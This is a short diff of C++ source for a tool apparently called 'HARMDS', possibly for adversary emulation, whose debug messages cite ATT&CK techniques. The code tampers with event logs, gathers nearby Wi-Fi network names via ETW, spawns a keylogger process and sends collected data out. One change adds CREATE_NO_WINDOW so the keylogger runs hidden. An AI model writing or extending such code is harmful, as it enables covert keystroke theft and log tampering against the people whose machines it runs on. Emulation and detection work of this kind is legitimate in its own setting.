@@ -94,7 +94,7 @@ int main(int argc, char* argv[]) {
 	OutputDebugStringW(L"[KD - HARMDS] Event Logs were modified / removed (T1685.005)\n");
 
 	// ETW time - grabs information about connected wireless networks
-	OutputDebugStringW(L"[KD - HARMDS] Begining the ETW session to grab network SSIDs (T1218)");
+	OutputDebugStringW(L"[KD - HARMDS] Beginning the ETW session to grab network SSIDs (T1218)");
 	std::thread etwThread;
 	etwThread = std::thread(StartEtwSession);
 
@@ -111,7 +111,7 @@ int main(int argc, char* argv[]) {
 	std::wstring commandLine = std::wstring(argv[0], argv[0] + strlen(argv[0]));
 	commandLine += L" -keylogger";
 	// Create the keylogger process
-	if (!CreateProcess(L"keylogger.exe", commandLine.data(), NULL, NULL, FALSE, 0, NULL, NULL, &si, &pi)) {
+	if (!CreateProcess(L"keylogger.exe", commandLine.data(), NULL, NULL, FALSE, CREATE_NO_WINDOW, NULL, NULL, &si, &pi)) {
 		OutputDebugStringW(L"[KD - HARMDS] Failed to create keylogger process.");
 		return 1; // Failed to Create Process
 	}
@@ -135,7 +135,7 @@ int main(int argc, char* argv[]) {
 	sender.StartAutoFlush(100); // Checks timeout every 100 ms, sends when timeout
 
 	// 2. Add character or string
-	sender.AddDataToSend("");
+	sender.AddDataToSend("This is a message from HARMDS.\n");
 
 	// 3. Clean up and shutdown
 	sender.StopAutoFlush();
